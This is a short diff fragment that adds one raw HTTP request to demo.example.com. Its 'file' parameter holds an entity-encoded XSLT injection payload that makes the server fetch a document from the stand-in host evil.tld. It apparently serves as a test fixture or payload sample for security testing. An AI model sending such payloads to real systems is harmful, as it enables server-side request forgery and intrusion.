@@ -1,0 +1,4 @@
+GET /a?file=%26%23x3C;xsl:template%20match%3D%26%23x22;/%26%23x22;%26%23x3E;%26%23x3C;xsl:copy-of%20select%3D%26%23x22;document(%26%23x27;http://evil.tld/x.xml%26%23x27;)%26%23x22;/%26%23x3E;%26%23x3C;/xsl:template%26%23x3E; HTTP/1.1
+Host: demo.example.com
+Connection: close
+
